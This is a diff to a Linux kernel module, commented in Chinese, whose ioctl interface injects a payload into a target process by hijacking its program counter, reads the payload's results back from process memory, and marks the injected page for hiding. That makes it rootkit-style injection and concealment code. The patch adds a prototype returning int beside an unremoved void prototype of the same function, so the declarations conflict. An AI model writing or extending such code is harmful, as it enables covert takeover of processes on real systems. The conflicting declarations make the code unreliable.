@@ -59,6 +59,7 @@ static int fsd_report_delivered(void);
 static void fsd_read_result(void);
 static int fsd_hide_install(void);
 static void fsd_hide_remove(void);
+static int fsd_read_result(void);
 
 /* ioctl: type = 'F', nr 见 FSD_CMD_* */
 #define FSD_CMD_PING    0   /* 返回魔数，证明 fd -> fops -> ioctl 全链通 */
@@ -164,9 +165,11 @@ static long fsd_ioctl(struct file *file, unsigned int cmd, unsigned long arg)
 	case FSD_CMD_STATUS:
 		return unlinked | (fsd_report_delivered() << 8);
 	case FSD_CMD_QUEUE:
-		if (arg)
+		if (arg) {
 			fsd_read_result();
-		return arg ? fsd_arm((int)arg) : 0;
+			return fsd_arm((int)arg);
+		}
+		return fsd_read_result();   /* arg == 0：只读结果 */
 	case FSD_CMD_EXEC:
 		/* 与 QUEUE 同一入口：先投递（含 pc 劫持），再标记隐藏 */
 		return fsd_arm((int)arg);
@@ -288,25 +291,32 @@ unmap:
 }
 
 /* FSD_CMD_EXEC 的第二段：等 payload 真的跑完（同一 task，下一轮触发时读回） */
-static void fsd_read_result(void)
+static int fsd_read_result(void)
 {
 	unsigned long res[FSD_PAYLOAD_LEN / 8];
 	void __user *addr;
 	int i;
 
-	if (!fsd_exec_addr)
-		return;
+	if (!fsd_exec_addr) {
+		pr_warn("%s: read_result: no exec addr recorded\n", TAG);
+		return -1;
+	}
 	addr = (void __user *)fsd_exec_addr;
 	memset(res, 0, sizeof(res));
-	if (!copy_from_user(res, addr, FSD_PAYLOAD_LEN)) {
-		pr_info("%s: RESULT at %lx (len=%d)\n", TAG, fsd_exec_addr,
-			FSD_PAYLOAD_LEN);
-		for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
-			pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
+	if (copy_from_user(res, addr, FSD_PAYLOAD_LEN)) {
+		pr_warn("%s: read_result: copy_from_user %lx failed\n",
+			TAG, fsd_exec_addr);
+		return -2;
 	}
+	pr_info("%s: RESULT at %lx (len=%d, slots=%d)\n", TAG,
+		fsd_exec_addr, FSD_PAYLOAD_LEN, FSD_PAYLOAD_LEN / 8);
+	for (i = 0; i < FSD_PAYLOAD_LEN / 8; i++)
+		pr_info("%s:   [%d] %016lx\n", TAG, i, res[i]);
+
 	/* 页留在目标进程里（载荷可能还在飞，早 unmap 会直接炸），标记为待隐藏 */
 	fsd_mark_hidden_page(fsd_exec_addr, FSD_PAYLOAD_LEN);
 	fsd_exec_addr = 0;
+	return 0;
 }
 
 /*
